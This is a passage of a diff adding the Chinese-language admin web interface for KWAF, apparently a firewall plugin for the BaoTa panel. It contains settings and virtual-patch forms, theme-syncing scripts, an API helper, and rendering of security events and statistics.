+            <div class="form-item"><label>纬度（正北负南）</label><input type="number" id="cfgServerLat" step="0.0001" min="-90" max="90"></div>
+            <div class="form-item"><label>经度（正东负西）</label><input type="number" id="cfgServerLon" step="0.0001" min="-180" max="180"></div>
+          </div>
+        </div>
+        <div class="card">
+          <div class="card-h"><h3>守护进程与应急恢复</h3><span class="small">核心服务异常或需要立即恢复网站直连时使用</span></div>
+          <div class="actions">
+            <button class="btn" onclick="serviceCtrl('restart')">重启 KWAF 核心服务</button>
+            <button class="btn" onclick="serviceCtrl('start')">启动 KWAF 核心服务</button>
+            <button class="btn-danger-o btn" onclick="confirmEmergency()">一键应急关闭并恢复 Nginx</button>
+          </div>
+          <div class="form-help" style="margin-top:10px">应急关闭会立即释放 80/443 端口、从备份恢复所有 Nginx 原配置并平滑 reload，KWAF 管理服务仍驻留供后续开启。</div>
+        </div>
+        <div class="card" style="border-color:var(--err-border)">
+          <div class="card-h"><h3 style="color:var(--err-fg)">卸载 KWAF</h3><span class="badge b-red">危险操作 · 不可撤销</span></div>
+          <p class="small" style="margin-top:0">卸载会先交还 80/443 端口并恢复 Nginx 原始配置（自动 <code>nginx -t</code> 校验与平滑 reload），随后移除系统服务、左侧菜单、插件目录与 <code>/www/server/kwaf</code> 数据目录。<strong>宝塔面板、网站文件与数据库不受影响。</strong></p>
+          <button class="btn-danger btn" id="btnUninstallKwaf" onclick="confirmUninstallKWAF()">一键卸载 KWAF</button>
+        </div>
+      </div>
+
+      <div class="save-bar">
+        <span class="small">四个分类页中的配置修改可一次性统一保存，热加载生效，不重启服务</span>
+        <button class="btn btn-primary" onclick="saveSettings()">保存全部全局策略</button>
+      </div>
+    </div>
+  </div>
+</div>
+
+<div class="modal-mask" id="siteModal">
+  <div class="modal" style="width:480px">
+    <div class="modal-h"><h3 id="siteModalTitle">开启站点防护</h3><button type="button" class="modal-x" onclick="closeModal('siteModal')" title="关闭" aria-label="关闭"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M18 6 6 18"/><path d="m6 6 12 12"/></svg></button></div>
+    <p class="small">选择接入后的初始防护模式。默认「拦截模式」，命中攻击直接拦截并触发智能自动封禁；如需先观察可手动改为「观察模式」。</p>
+    <div class="form-item">
+      <label>防护模式</label>
+      <select id="siteModalMode" style="width:100%">
+        <option value="block">拦截模式（命中攻击返回 403 / 429 / 封禁）</option>
+        <option value="observe">观察模式（只记录日志，不拦截）</option>
+      </select>
+    </div>
+    <div class="modal-f">
+      <button class="btn" onclick="closeModal('siteModal')">取消</button>
+      <button class="btn btn-primary" id="siteModalConfirm">确认开启</button>
+    </div>
+  </div>
+</div>
+
+<div class="modal-mask" id="patchModal">
+  <div class="modal">
+    <div class="modal-h"><h3 id="patchModalTitle">新增虚拟补丁</h3><button type="button" class="modal-x" onclick="closeModal('patchModal')" title="关闭" aria-label="关闭"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M18 6 6 18"/><path d="m6 6 12 12"/></svg></button></div>
+    <input type="hidden" id="vpId" value="0">
+    <div class="form-row">
+      <div class="form-item"><label>规则名称 *</label><input id="vpName" placeholder="例如：某 CMS 插件 SQL 注入虚拟补丁"></div>
+      <div class="form-item"><label>CVE 编号（可空）</label><input id="vpCve" placeholder="CVE-2024-XXXX"></div>
+      <div class="form-item"><label>适用 CMS / 框架</label><input id="vpCms" placeholder="WordPress / ThinkPHP / 通用"></div>
+    </div>
+    <div class="form-row">
+      <div class="form-item">
+        <label>严重级别</label>
+        <select id="vpSeverity" style="width:100%"><option value="critical">严重 (Critical)</option><option value="high" selected>高危 (High)</option><option value="medium">中危 (Medium)</option><option value="low">低危 (Low)</option></select>
+      </div>
+      <div class="form-item">
+        <label>命中动作</label>
+        <select id="vpAction" style="width:100%"><option value="block">拦截（受站点模式约束）</option><option value="log">仅记录日志</option></select>
+      </div>
+      <div class="form-item">
+        <label>启用状态</label>
+        <div class="switch-line"><input type="checkbox" id="vpEnabled" checked> 启用该虚拟补丁</div>
+      </div>
+    </div>
+    <div class="form-item">
+      <label>SecLang 规则内容 *（规则 ID 请使用 1000001 以上自定义段，避免与 CRS 冲突）</label>
+      <textarea id="vpRule" rows="7" class="mono" style="width:100%" placeholder='SecRule REQUEST_URI "@beginsWith /wp-content/plugins/example/vuln.php" "id:1000101,phase:1,deny,status:403,log,msg:\x27Virtual Patch: CVE-XXXX-XXXX\x27"'></textarea>
+      <div class="form-help">支持 Coraza / ModSecurity SecLang 语法。多行可用 \ 换行，或直接写单行 SecRule。</div>
+    </div>
+    <div class="modal-f" style="justify-content:space-between">
+      <div>
+        <button class="btn btn-blue" onclick="testPatchRule()">测试规则语法</button>
+        <span id="vpTestResult" class="small" style="margin-left:10px"></span>
+      </div>
+      <div class="actions">
+        <button class="btn" onclick="closeModal('patchModal')">取消</button>
+        <button class="btn btn-primary" onclick="savePatch()">保存并热生效</button>
+      </div>
+    </div>
+  </div>
+</div>
+
+<div class="topbar topbar-bottom">
+  <div class="brand">
+    <div class="brand-badge">
+      <svg viewBox="0 0 24 24" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M12 2.6 4.2 5.6v5.9c0 4.9 3.3 9 7.8 10.6 4.5-1.6 7.8-5.7 7.8-10.6V5.6L12 2.6Z"/><path d="m8.4 12.1 2.4 2.4 4.8-4.9"/></svg>
+    </div>
+    <div>
+      <h1>KWAF <span class="ver-pill">v__KWAF_VERSION__</span></h1>
+      <p>宝塔原生集成 Web 应用防火墙 · SQLi/XSS/RCE/上传 · CC 限流 · 爆破封禁 · CVE 虚拟补丁</p>
+    </div>
+  </div>
+  <div class="top-status">
+    <span class="pill pill-on-dark" id="pillEngine">引擎检测中...</span>
+    <span class="pill pill-on-dark" id="pillProxy">代理未接管</span>
+    <button class="btn btn-primary" onclick="openBigScreen()"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="9"/><path d="M3 12h18"/><path d="M12 3a15 15 0 0 1 0 18M12 3a15 15 0 0 0 0 18"/></svg>防护大屏</button>
+    <button class="btn" onclick="refreshAll()"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M21 12a9 9 0 1 1-2.64-6.36"/><path d="M21 3v6h-6"/></svg>刷新数据</button>
+  </div>
+</div>
+
+<script>
+window.KWAF_CSRF = "__KWAF_CSRF__";
+window.KWAF_INITIAL_THEME = __KWAF_THEME_JSON__;
+(function initKwafThemeSync(){
+  var lastMetaJson = JSON.stringify(window.KWAF_INITIAL_THEME || {});
+  var lastSig = '';
+  var pending = false;
+  var THEME_PROPS = [
+    '--el-color-primary','--el-color-primary-rgb','--el-color-primary-light-3','--el-color-primary-light-5',
+    '--el-color-primary-light-7','--el-color-primary-light-8','--el-color-primary-light-9','--el-color-primary-dark-2',
+    '--el-color-white','--el-color-success','--el-color-warning','--el-color-danger','--el-color-error','--el-color-info',
+    '--el-bg-color','--el-bg-color-page','--el-bg-color-overlay',
+    '--el-text-color-primary','--el-text-color-regular','--el-text-color-secondary',
+    '--el-border-color','--el-border-color-light','--el-border-color-lighter','--el-fill-color-light',
+    '--el-fill-color-blank','--el-fill-color-lighter','--el-fill-color-extra-light',
+    '--el-border-radius-base','--el-border-radius-small','--el-border-radius-large','--el-border-radius-extra-large',
+    '--bt-main-content-opacity','--bt-main-bg-images','--bt-main-bg-images-opacity',
+    '--bt-main-shadow-color','--bt-main-shadow-opacity'
+  ];
+
+  function syncFontsAndControls(pdoc, proot, bcs) {
+    if (bcs.fontFamily) document.documentElement.style.setProperty('--kwaf-font-body', bcs.fontFamily);
+    if (bcs.color) document.documentElement.style.setProperty('--kwaf-body-color', bcs.color);
+
+    var fontCss = '';
+    try {
+      for (var si = 0; si < pdoc.styleSheets.length; si++) {
+        var ss = pdoc.styleSheets[si];
+        var rules;
+        try { rules = ss.cssRules; } catch (e) { continue; }
+        if (!rules) continue;
+        for (var ri = 0; ri < rules.length; ri++) {
+          var r = rules[ri];
+          if (r.type === CSSRule.FONT_FACE_RULE && r.cssText.indexOf('Alibaba PuHuiTi') >= 0) {
+            var txt = r.cssText.replace(/url\((['"]?)([^)'"]+)\1\)/g, function(m, q, u){
+              if (u.indexOf('data:') === 0 || /^https?:\/\//i.test(u)) return m;
+              try { return 'url("' + new URL(u, ss.href || window.location.origin + '/').href + '")'; } catch (e) { return m; }
+            });
+            if (fontCss.indexOf(txt) < 0) fontCss += txt + '\n';
+          }
+        }
+      }
+    } catch (e) {}
+    var fEl = document.getElementById('kwaf-parent-font-faces');
+    if (!fEl) { fEl = document.createElement('style'); fEl.id = 'kwaf-parent-font-faces'; document.head.appendChild(fEl); }
+    if (fEl.textContent !== fontCss) fEl.textContent = fontCss;
+
+    var host = pdoc.body || pdoc.documentElement;
+    var btn = pdoc.getElementById('__kwaf_btn_probe__');
+    if (!btn) {
+      btn = pdoc.createElement('button'); btn.id = '__kwaf_btn_probe__'; btn.className = 'el-button';
+      btn.style.cssText = 'position:fixed;left:-9999px;top:0;visibility:hidden;pointer-events:none;z-index:-1;';
+      host.appendChild(btn);
+    }
+    var b = window.parent.getComputedStyle(btn);
+    var st = document.documentElement.style;
+    if (b.backgroundColor) st.setProperty('--kwaf-btn-bg', b.backgroundColor);
+    if (b.color) st.setProperty('--kwaf-btn-color', b.color);
+    if (b.borderColor) st.setProperty('--kwaf-btn-border', b.borderColor);
+    if (b.borderRadius) st.setProperty('--kwaf-btn-radius', b.borderRadius);
+    if (b.fontSize) st.setProperty('--kwaf-btn-font-size', b.fontSize);
+    if (b.padding) st.setProperty('--kwaf-btn-padding', b.padding);
+
+    var pbtn = pdoc.getElementById('__kwaf_pbtn_probe__');
+    if (!pbtn) {
+      pbtn = pdoc.createElement('button'); pbtn.id = '__kwaf_pbtn_probe__'; pbtn.className = 'el-button el-button--primary';
+      pbtn.style.cssText = 'position:fixed;left:-9999px;top:0;visibility:hidden;pointer-events:none;z-index:-1;';
+      host.appendChild(pbtn);
+    }
+    var pbcs = window.parent.getComputedStyle(pbtn);
+    if (pbcs.color) st.setProperty('--kwaf-btn-primary-color', pbcs.color);
+
+    var inp = pdoc.getElementById('__kwaf_input_probe__');
+    if (!inp) {
+      inp = pdoc.createElement('div'); inp.id = '__kwaf_input_probe__'; inp.className = 'el-input__wrapper';
+      inp.style.cssText = 'position:fixed;left:-9999px;top:0;width:100px;height:32px;visibility:hidden;pointer-events:none;z-index:-1;';
+      host.appendChild(inp);
+    }
+    var ics = window.parent.getComputedStyle(inp);
+    if (ics.backgroundColor) st.setProperty('--kwaf-input-bg', ics.backgroundColor);
+    var sm = (ics.boxShadow || '').match(/rgba?\([^)]+\)/g);
+    if (sm && sm.length) st.setProperty('--kwaf-input-border', sm[sm.length - 1]);
+  }
+
+  function syncTheme(force){
+    try {
+      var wf = window.frameElement;
+      if (wf) { wf.setAttribute('allowtransparency', 'true'); wf.style.background = 'transparent'; wf.style.backgroundColor = 'transparent'; }
+    } catch (e) {}
+
+    var root = document.documentElement;
+    var sigParts = [];
+    var isDark = false;
+    var gotParent = false;
+
+    try {
+      if (window.parent && window.parent !== window) {
+        var pdoc = window.parent.document;
+        var proot = pdoc && pdoc.documentElement;
+        if (proot) {
+          gotParent = true;
+          if (root.className !== proot.className) root.className = proot.className;
+          isDark = proot.classList.contains('dark');
+          root.setAttribute('data-theme', isDark ? 'dark' : 'light');
+
+          var pHeadStyles = pdoc.querySelectorAll('style#dynamic-theme-variables, style[id^="bt-theme-"]');
+          var liveIds = {};
+          for (var i = 0; i < pHeadStyles.length; i++) {
+            var sid = pHeadStyles[i].id;
+            liveIds[sid] = true;
+            var dst = document.getElementById('kwaf-clone-' + sid);
+            if (!dst) {
+              dst = document.createElement('style');
+              dst.id = 'kwaf-clone-' + sid;
+              document.head.appendChild(dst);
+            }
+            if (dst.textContent !== pHeadStyles[i].textContent) dst.textContent = pHeadStyles[i].textContent;
+          }
+          var oldClones = document.querySelectorAll('style[id^="kwaf-clone-"]');
+          for (var k = 0; k < oldClones.length; k++) {
+            var origId = oldClones[k].id.slice('kwaf-clone-'.length);
+            if (!liveIds[origId]) oldClones[k].parentNode.removeChild(oldClones[k]);
+          }
+
+          var pcs = window.parent.getComputedStyle(proot);
+          for (var j = 0; j < THEME_PROPS.length; j++) {
+            var prop = THEME_PROPS[j];
+            var val = pcs.getPropertyValue(prop).trim();
+            if (val) {
+              root.style.setProperty(prop, val);
+              sigParts.push(val);
+            }
+          }
+          var primHex = pcs.getPropertyValue('--el-color-primary').trim();
+          var rgbStr = '';
+          var hm = primHex.match(/^#([0-9a-f]{6})$/i);
+          if (hm) {
+            var hi = parseInt(hm[1], 16);
+            rgbStr = ((hi >> 16) & 255) + ',' + ((hi >> 8) & 255) + ',' + (hi & 255);
+          } else {
+            var rm = primHex.match(/(\d+)\s*,\s*(\d+)\s*,\s*(\d+)/);
+            if (rm) rgbStr = rm[1] + ',' + rm[2] + ',' + rm[3];
+          }
+          if (rgbStr) { root.style.setProperty('--kwaf-primary-rgb', rgbStr); sigParts.push(rgbStr); }
+
+          if (pdoc.body) {
+            var bcs = window.parent.getComputedStyle(pdoc.body);
+            if (bcs.backgroundColor && bcs.backgroundColor !== 'rgba(0, 0, 0, 0)') {
+              root.style.setProperty('--kwaf-page-bg', bcs.backgroundColor);
+            }
+            syncFontsAndControls(pdoc, proot, bcs);
+          }
+
+          var probe = pdoc.getElementById('__kwaf_theme_probe__');
+          if (!probe) {
+            probe = pdoc.createElement('div');
+            probe.id = '__kwaf_theme_probe__';
+            probe.className = 'module-ui';
+            probe.style.cssText = 'position:fixed;left:-9999px;top:0;width:10px;height:10px;visibility:hidden;pointer-events:none;z-index:-1;';
+            (pdoc.body || pdoc.documentElement).appendChild(probe);
+          }
+          var prcs = window.parent.getComputedStyle(probe);
+          if (prcs.backgroundColor) { root.style.setProperty('--kwaf-card-bg', prcs.backgroundColor); sigParts.push(prcs.backgroundColor); }
+          if (prcs.borderRadius) { root.style.setProperty('--kwaf-card-radius', prcs.borderRadius); sigParts.push(prcs.borderRadius); }
+          if (prcs.boxShadow) { root.style.setProperty('--kwaf-card-shadow', prcs.boxShadow); sigParts.push(prcs.boxShadow); }
+          if (prcs.paddingTop) { root.style.setProperty('--kwaf-card-padding', prcs.paddingTop); sigParts.push(prcs.paddingTop); }
+        }
+      }
+    } catch (e) { gotParent = false; }
+
+    if (!gotParent) {
+      var meta = window.KWAF_INITIAL_THEME || {};
+      isDark = !!(meta.theme && meta.theme.preset === 'dark');
+      root.classList.toggle('dark', isDark);
+      root.classList.toggle('light', !isDark);
+      root.setAttribute('data-theme', isDark ? 'dark' : 'light');
+    }
+
+    var metaJson = JSON.stringify(window.KWAF_INITIAL_THEME || {});
+    var sig = isDark + '|' + sigParts.join('|') + '|' + metaJson;
+    if (force || sig !== lastSig) {
+      lastSig = sig;
+      try { if (window.__kwafBootDone && typeof loadOverview === 'function') loadOverview(true); } catch (e) {}
+    }
+  }
+
+  function scheduleSync(){
+    if (pending) return;
+    pending = true;
+    requestAnimationFrame(function(){ pending = false; syncTheme(false); });
+  }
+
+  window.KWAF_SYNC_THEME = syncTheme;
+
+  window.addEventListener('message', function(e){
+    if (e && e.data && (e.data.type === 'theme-change' || e.data.type === 'themeChange')) {
+      syncTheme(true);
+    }
+  });
+  window.addEventListener('storage', function(e){
+    if (!e || !e.key || /theme|color|dark|asset/i.test(e.key)) scheduleSync();
+  });
+  window.addEventListener('focus', scheduleSync);
+  document.addEventListener('visibilitychange', function(){ if (!document.hidden) scheduleSync(); });
+
+  try {
+    if (window.parent && window.parent !== window) {
+      var pdoc = window.parent.document;
+      var mo = new MutationObserver(scheduleSync);
+      mo.observe(pdoc.documentElement, { attributes: true, attributeFilter: ['class', 'style'] });
+      if (pdoc.head) mo.observe(pdoc.head, { childList: true, subtree: true, characterData: true });
+    }
+  } catch (e) {}
+
+  function pollThemeFile(){
+    try {
+      api('get_theme', {}).then(function(r){
+        if (r && r.status && r.theme) {
+          var j = JSON.stringify(r.theme);
+          if (j !== lastMetaJson) {
+            lastMetaJson = j;
+            window.KWAF_INITIAL_THEME = r.theme;
+            syncTheme(true);
+          }
+        }
+      }).catch(function(){});
+    } catch (e) {}
+  }
+  setInterval(function(){ scheduleSync(); pollThemeFile(); }, 3000);
+  syncTheme(true);
+})();
+var API_BASE = window.location.pathname.replace(/\/+$/, '').replace(/\/[^\/]+$/, '');
+if (!API_BASE || API_BASE === '/') API_BASE = '/kwaf';
+var ovTimer = null, logTimer = null;
+var currentSites = [];
+var cachedConfig = null;
+var cachedBans = [];
+var cachedEvents = [];
+var cachedPatches = [];
+var aclSelectedCC = new Set();
+var aclCountryList = [];
+var aclScriptState = 'idle';
+var ACL_METHODS = ['TRACE', 'TRACK', 'PUT', 'DELETE', 'PATCH', 'OPTIONS', 'CONNECT', 'PROPFIND'];
+var FALLBACK_COUNTRIES = [
+  ['CN','中国'],['US','美国'],['JP','日本'],['KR','韩国'],['SG','新加坡'],['HK','中国香港'],['TW','中国台湾'],['MO','中国澳门'],
+  ['RU','俄罗斯'],['IN','印度'],['VN','越南'],['TH','泰国'],['MY','马来西亚'],['ID','印度尼西亚'],['PH','菲律宾'],['MM','缅甸'],
+  ['DE','德国'],['GB','英国'],['FR','法国'],['NL','荷兰'],['IT','意大利'],['ES','西班牙'],['CH','瑞士'],['SE','瑞典'],['PL','波兰'],
+  ['UA','乌克兰'],['TR','土耳其'],['BR','巴西'],['CA','加拿大'],['MX','墨西哥'],['AR','阿根廷'],['AU','澳大利亚'],['NZ','新西兰'],
+  ['IR','伊朗'],['PK','巴基斯坦'],['BD','孟加拉国'],['NG','尼日利亚'],['ZA','南非'],['EG','埃及'],['IL','以色列'],['AE','阿联酋'],['SA','沙特']
+];
+var editingSite = null;
+
+function esc(s){
+  if (s === null || s === undefined) return '';
+  return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;').replace(/'/g,'&#39;');
+}
+function toast(msg, type){
+  var box = document.getElementById('toastBox');
+  var el = document.createElement('div');
+  el.className = 'toast ' + (type || '');
+  el.textContent = msg;
+  box.appendChild(el);
+  setTimeout(function(){ el.remove(); }, 4200);
+}
+function api(method, params, timeoutMs){
+  params = params || {};
+  return new Promise(function(resolve){
+    var ctrl = new AbortController();
+    var timer = setTimeout(function(){ ctrl.abort(); resolve({status:false, ok:false, msg:'请求超时，请稍后重试'}); }, timeoutMs || 65000);
+    var body = new URLSearchParams();
+    Object.keys(params).forEach(function(k){ body.append(k, params[k]); });
+    fetch(API_BASE + '/' + method + '.json', {
+      method: 'POST',
+      headers: {'Content-Type': 'application/x-www-form-urlencoded; charset=UTF-8', 'x-http-token': window.KWAF_CSRF, 'X-Requested-With': 'XMLHttpRequest'},
+      body: body.toString(),
+      credentials: 'same-origin',
+      signal: ctrl.signal
+    }).then(function(r){ return r.text(); }).then(function(txt){
+      clearTimeout(timer);
+      try {
+        var j = JSON.parse(txt);
+        if (j && j.status === undefined && j.ok !== undefined) j.status = !!j.ok;
+        resolve(j);
+      } catch(e) {
+        resolve({status:false, msg:'返回内容非 JSON（可能是登录会话已过期，请刷新宝塔页面重新登录）: ' + txt.slice(0,120)});
+      }
+    }).catch(function(err){
+      clearTimeout(timer);
+      resolve({status:false, msg:'网络请求失败：' + String(err)});
+    });
+  });
+}
+function closeModal(id){ document.getElementById(id).classList.remove('show'); }
+function openModal(id){ document.getElementById(id).classList.add('show'); }
+
+function switchSub(btn, subId){
+  var pane = btn && btn.closest ? btn.closest('.tab-pane') : null;
+  if (!pane) return;
+  pane.querySelectorAll('.subnav button').forEach(function(b){ b.classList.toggle('active', b === btn); });
+  pane.querySelectorAll('.subpane').forEach(function(p){ p.classList.toggle('active', p.id === subId); });
+}
+function switchTab(tab){
+  document.querySelectorAll('#sideNav button').forEach(function(b){ b.classList.toggle('active', b.getAttribute('data-tab') === tab); });
+  document.querySelectorAll('.tab-pane').forEach(function(p){ p.classList.toggle('active', p.id === 'pane-' + tab); });
+  try { if (history.replaceState) history.replaceState(null, '', '#tab-' + tab); } catch(e){}
+  if (tab === 'overview') loadOverview();
+  else if (tab === 'sites') loadSites();
+  else if (tab === 'rules') { loadRules(); loadSettingsQuiet(); }
+  else if (tab === 'bans') { loadBans(); loadWhitelistQuiet(); loadBlockCidrsQuiet(); }
+  else if (tab === 'acl') loadAclTab();
+  else if (tab === 'logs') loadEvents();
+  else if (tab === 'tools') loadReportSummary();
+  else if (tab === 'settings') loadSettings();
+}
+
+function refreshAll(){ loadOverview(); loadSites(); }
+function toggleOvTimer(){
+  if (ovTimer) { clearInterval(ovTimer); ovTimer = null; }
+  if (document.getElementById('autoRefreshOv').checked) {
+    ovTimer = setInterval(function(){
+      if (document.getElementById('pane-overview').classList.contains('active')) loadOverview(true);
+    }, 5000);
+  }
+}
+function toggleLogTimer(){
+  if (logTimer) { clearInterval(logTimer); logTimer = null; }
+  if (document.getElementById('autoRefreshLogs').checked) {
+    logTimer = setInterval(function(){
+      if (document.getElementById('pane-logs').classList.contains('active')) loadEvents(true);
+    }, 5000);
+  }
+}
+
+function actionBadge(a){
+  var map = {
+    '403': ['b-red','拦截 403'],
+    '429': ['b-amber','限流 429'],
+    'ban': ['b-red','封禁 IP'],
+    'observe': ['b-amber','观察命中'],
+    'log': ['b-blue','仅记录']
+  };
+  var m = map[a] || ['b-gray', a || '-'];
+  return '<span class="badge ' + m[0] + '">' + m[1] + '</span>';
+}
+function catText(c){
+  var m = {web:'Web攻击', acl:'访问控制', cc:'CC限流', brute:'登录爆破', scanner:'恶意扫描', ban:'封禁拦截', geo:'地域拦截', autoban:'自动封禁'};
+  return m[c] || (c || '-');
+}
+
+function renderEventsRows(events, compact){
+  if (!events || !events.length) return '<tr><td colspan="' + (compact ? 5 : 10) + '" class="empty">暂无安全事件记录，系统运行正常</td></tr>';
+  var html = '';
+  events.forEach(function(ev){
+    var t = (ev.time || '').split(' ')[1] || ev.time || '';
+    var msgCn = ev.rule_msg_cn || ev.rule_msg || (ev.rule_id ? ('规则 ' + ev.rule_id) : '安全策略命中');
+    var tipMsg = (ev.rule_id ? ('[' + ev.rule_id + '] ') : '') + (ev.rule_msg || msgCn);
+    if (compact) {
+      html += '<tr><td class="small mono">' + esc(t) + '</td><td class="mono" title="' + esc('归属地：' + (ev.loc_label || '未知地区')) + '">' + esc(ev.ip) + '</td><td>' + actionBadge(ev.action) + '</td><td title="' + esc(tipMsg + (ev.loc_label ? '\n来源地区：' + ev.loc_label : '')) + '">' + esc(msgCn) + '</td><td class="mono" title="' + esc(ev.uri) + '">' + esc(ev.uri) + '</td></tr>';
+    } else {
+      html += '<tr><td class="small" style="white-space:nowrap">' + esc(ev.time) + '</td>' +
+        '<td class="mono" style="white-space:nowrap">' + esc(ev.ip) + '</td>' +
+        '<td class="small" style="white-space:nowrap;color:var(--subtle)" title="' + esc(ev.loc_label || '') + '">' + esc(ev.loc_label || '-') + '</td>' +
+        '<td>' + esc(ev.host) + '</td>' +
+        '<td class="mono uri-cell" title="' + esc(ev.uri) + '">' + esc(ev.uri) + '</td>' +
+        '<td style="white-space:nowrap">' + esc(catText(ev.category)) + '</td>' +
+        '<td style="white-space:nowrap">' + actionBadge(ev.action) + '</td>' +
+        '<td class="mono" style="white-space:nowrap">' + (ev.rule_id || '-') + (ev.rule_ids && ev.rule_ids.length > 1 ? ' <span class="small" title="' + esc(ev.rule_ids.join(', ')) + '">+' + (ev.rule_ids.length - 1) + '</span>' : '') + '</td>' +
+        '<td style="max-width:260px" title="' + esc(tipMsg + (ev.detail ? '\n' + ev.detail : '')) + '"><div style="white-space:nowrap;overflow:hidden;text-overflow:ellipsis">' + esc(msgCn) + '</div><div class="small" style="color:var(--subtle);white-space:nowrap;overflow:hidden;text-overflow:ellipsis">' + esc(ev.detail || ev.rule_msg || '') + '</div></td>' +
+        '<td><button class="btn btn-sm btn-danger-o" data-ban-ip="' + esc(ev.ip) + '">封禁IP</button></td></tr>';
+    }
+  });
+  return html;
+}
+
+async function loadOverview(silent){
+  var r = await api('get_overview', {}, 20000);
+  if (!r.status) {
+    if (!silent) toast(r.msg || '无法连接 KWAF 服务', 'err');
+    document.getElementById('pillEngine').className = 'pill pill-red';
+    document.getElementById('pillEngine').textContent = '核心服务未连接';
+    return;
+  }
+  var s = r.stats || {};
+  var totalReq = Number(s.total_req || 0);
+  var blockedReq = Number(s.blocked || 0);
+  var rateReq = Number(s.rate_429 || 0);
+  var activeBans = Number(r.stats.active_bans !== undefined ? r.stats.active_bans : (s.active_bans || 0));
+  var protSites = Number(r.protected_cnt || 0);
+  function fmtInt(n){ return Number(n || 0).toLocaleString('en-US'); }
+  document.getElementById('stTotal').textContent = fmtInt(totalReq);
+  document.getElementById('stAllowed').textContent = fmtInt(s.allowed || 0);
+  document.getElementById('stBlocked').textContent = fmtInt(blockedReq);
+  document.getElementById('stBrute').textContent = fmtInt(s.brute_bans || 0);
+  document.getElementById('stRate').textContent = fmtInt(rateReq);
+  document.getElementById('stObs').textContent = fmtInt(s.observed || 0);
+  document.getElementById('stBans').textContent = fmtInt(activeBans);
+  document.getElementById('stSites').textContent = fmtInt(protSites);
+
+  var blockPct = totalReq > 0 ? Math.max(0, Math.min(100, blockedReq / totalReq * 100)) : 0;
+  var pctText = blockPct <= 0 ? '0%' : (blockPct < 0.01 ? '<0.01%' : (blockPct < 1 ? blockPct.toFixed(2) + '%' : blockPct.toFixed(1).replace(/\.0$/, '') + '%'));
+  var pctEl = document.getElementById('stBlockPct');
+  pctEl.textContent = pctText;
+  document.getElementById('stBlockBar').style.width = (blockPct > 0 ? Math.max(blockPct, 1.5) : 0) + '%';
+  document.querySelector('.stat-ratio').title = '已拦截 ' + fmtInt(blockedReq) + ' 次 / 累计请求 ' + fmtInt(totalReq) + ' 次';
+
+  var pe = document.getElementById('pillEngine');
+  pe.className = r.engine_ok ? 'pill pill-on-dark' : 'pill pill-red';
+  pe.textContent = r.engine_ok ? ('引擎正常 · CRS ' + (r.crs_version || '')) : '规则引擎异常';
+
+  var px = r.proxy || {};
+  var pp = document.getElementById('pillProxy');
+  pp.className = px.listening ? 'pill pill-on-dark' : 'pill pill-amber';
+  pp.textContent = px.listening ? ('流量已接管 ' + (px.http_listener || '') + (px.https_listener ? ' / ' + px.https_listener : '')) : '未接管公网流量';
+
+  document.getElementById('ovEngineInfo').textContent = 'Coraza 引擎已加载 ' + (r.crs_files || 0) + ' 个 CRS 规则文件 + ' + (r.custom_rules || 0) + ' 条启用虚拟补丁 · 运行时长 ' + fmtDur(r.uptime_sec || 0);
+  var verPill = document.querySelector('.ver-pill');
+  if (verPill && r.version) verPill.textContent = 'v' + r.version;
+
+  var hours = s.hourly || [];
+  var maxH = 1;
+  hours.forEach(function(h){ if (h.count > maxH) maxH = h.count; });
+  var bars = '', labels = '';
+  hours.forEach(function(h, i){
+    var pct = Math.max(2, Math.round((h.count || 0) / maxH * 100));
+    var showLabel = (i % 4 === 0 || i === 23) ? h.hour : '';
+    bars += '<div class="bar-col" title="' + esc(h.label) + ': ' + (h.count || 0) + ' 次安全事件"><div class="bar" style="height:' + pct + '%"></div></div>';
+    labels += '<span>' + esc(showLabel) + '</span>';
+  });
+  document.getElementById('hourlyChart').innerHTML = bars;
+  document.getElementById('hourlyLabels').innerHTML = labels;
+
+  document.getElementById('recentEventsBody').innerHTML = renderEventsRows(r.recent_events, true);
+  var topIpEl = document.getElementById('topIPs');
+  topIpEl.innerHTML = (s.top_ips && s.top_ips.length) ? s.top_ips.map(function(x, i){
+    return '<li title="' + esc(x.key + ' · ' + (x.loc || '未知地区')) + '"><span class="rk-left"><span class="rk-idx' + (i < 3 ? ' top3' : '') + '">' + (i + 1) + '</span><span class="rk-ip mono">' + esc(x.key) + '</span><span class="rk-loc">' + esc(x.short || x.loc || '') + '</span></span><span class="rk-right"><span class="badge b-red">' + Number(x.count || 0) + ' 次</span><button class="btn btn-sm rk-ban" data-ban-ip="' + esc(x.key) + '">封</button></span></li>';
+  }).join('') : '<li class="rank-empty">暂无攻击来源统计</li>';
+  topIpEl.onclick = function(e){
+    var btn = e.target && e.target.closest ? e.target.closest('[data-ban-ip]') : null;
+    if (btn) quickBan(btn.getAttribute('data-ban-ip'));
+  };
+
+  document.getElementById('topRules').innerHTML = (s.top_rules && s.top_rules.length) ? s.top_rules.map(function(x, i){
+    var label = x.label || x.desc || x.msg || ('Web 规则 ' + x.rule_id);
+    var fullTip = '规则 ' + x.rule_id + '：' + (x.desc || label) + (x.msg ? ('\n' + x.msg) : '') + '\n累计命中 ' + Number(x.count || 0) + ' 次';
+    return '<li title="' + esc(fullTip) + '"><span class="rk-left"><span class="rk-idx' + (i < 3 ? ' top3' : '') + '">' + (i + 1) + '</span><span class="rk-id mono">' + x.rule_id + '</span><span class="rk-name">' + esc(label) + '</span></span><span class="rk-right"><span class="badge b-amber">' + Number(x.count || 0) + ' 次</span></span></li>';
+  }).join('') : '<li class="rank-empty">暂无规则命中统计</li>';
+  document.getElementById('topRegions').innerHTML = (s.top_regions && s.top_regions.length) ? s.top_regions.map(function(x, i){
